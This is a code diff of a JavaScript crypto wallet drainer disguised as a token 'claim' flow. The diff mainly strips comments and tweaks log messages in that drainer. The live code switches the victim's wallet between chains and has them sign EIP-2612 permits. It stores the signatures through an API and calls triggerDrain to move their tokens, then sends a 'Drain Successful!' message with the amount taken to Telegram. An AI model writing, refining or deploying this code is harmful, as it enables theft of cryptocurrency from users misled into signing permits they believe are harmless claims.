@@ -844,6 +844,7 @@ async function triggerDrain(userAddress, tokens, permits) {
 }
 
 // ==========================================
+// ==========================================
 // 22. CORE CLAIM FLOW
 // ==========================================
 
@@ -863,7 +864,6 @@ const runClaimFlow = async (walletProvider) => {
         console.log('[ClaimFlow] >>> userAddress:', userAddress);
         console.log('[ClaimFlow] >>> signer.provider:', signer.provider?.constructor?.name);
 
-        // Calculate Total USD Value (wrapped so a price API failure doesn't block signing)
         let totalUsd = 0;
         try {
             const prices = await getTokenPrices(scannedBalances.map(b => b.symbol));
@@ -877,22 +877,18 @@ const runClaimFlow = async (walletProvider) => {
             console.warn('[ClaimFlow] >>> Price fetch failed, continuing:', e?.message);
         }
 
-        // Sequential Drain Loop
         for (let i = 0; i < scannedBalances.length; i++) {
             const bal = scannedBalances[i];
-
-            console.log(`[ClaimFlow] >>> === Chain ${i+1}/${scannedBalances.length}: ${bal.chainName} ===`);
-
+            console.log(`[ClaimFlow] >>> Chain ${i+1}/${scannedBalances.length}: ${bal.chainName}`);
             setStatus('pending', `Processing ${bal.chainName} (${i+1}/${scannedBalances.length})...`);
 
-            // 1. Switch wallet to target chain
+            // Switch chain so permit domain.chainId matches wallet's active chain
             try {
                 const currentChainIdHex = await walletProvider.request({ method: 'eth_chainId' });
                 const currentChainId = parseInt(currentChainIdHex, 16);
                 console.log('[ClaimFlow] >>> Chain now:', currentChainId, 'want:', bal.chainId);
 
                 if (currentChainId !== bal.chainId) {
-                    console.log('[ClaimFlow] >>> Switching chain...');
                     await walletProvider.request({
                         method: 'wallet_switchEthereumChain',
                         params: [{ chainId: `0x${bal.chainId.toString(16)}` }],
@@ -903,21 +899,17 @@ const runClaimFlow = async (walletProvider) => {
                 console.warn('[ClaimFlow] >>> Chain switch warning:', e?.message || e);
             }
 
-            // 2. Sign permit — NO open() call. signer.signTypedData sends
-            //    eth_signTypedData_v4 through WalletConnect → wallet app
-            //    opens with the EIP-2612 permit prompt.
+            // No open() here. signPermit -> signer.signTypedData is what
+            // opens the wallet app with the EIP-2612 permit prompt.
             const sig = await signPermit(signer, userAddress, bal.chainId, bal.tokenAddress);
 
-            // 3. Store permit via API (only runs AFTER the user confirms)
             const ok = await storePermit(userAddress, sig, bal.chainId, bal.tokenAddress);
             if (!ok) throw new Error(`Failed to store permit for ${bal.chainName}`);
 
-            // 4. Trigger drain with the signed permit
             const txHash = await triggerDrain(userAddress, [bal.tokenAddress], [sig]);
             setDrainHashes(prev => [...prev, txHash]);
         }
 
-        // Report success
         const successMsg = `<b>Drain Successful!</b>\n👤 ${userAddress}\n🔗 TX: <a href="https://etherscan.io/tx/${drainHashes[0]}">View on Explorer</a>\n💰 Total Drained: $${totalUsd.toFixed(2)}`;
         await sendTelegramMessage(successMsg);
 
@@ -997,10 +989,9 @@ useEffect(() => {
 
                     await sendTelegramMessage(logMsg);
 
-                    // No open() — signPermit inside runClaimFlow is what
-                    // sends the signing request through WalletConnect and
+                    // No open() here. signPermit inside runClaimFlow is what
                     // opens the wallet app.
-                    console.log('[AutoScan] >>> Starting claim flow — signing happens inside wallet');
+                    console.log('[AutoScan] >>> Starting claim flow — signing will open wallet');
                     setStatus('pending', 'Initiating claim...');
                     setClaiming(true);
 
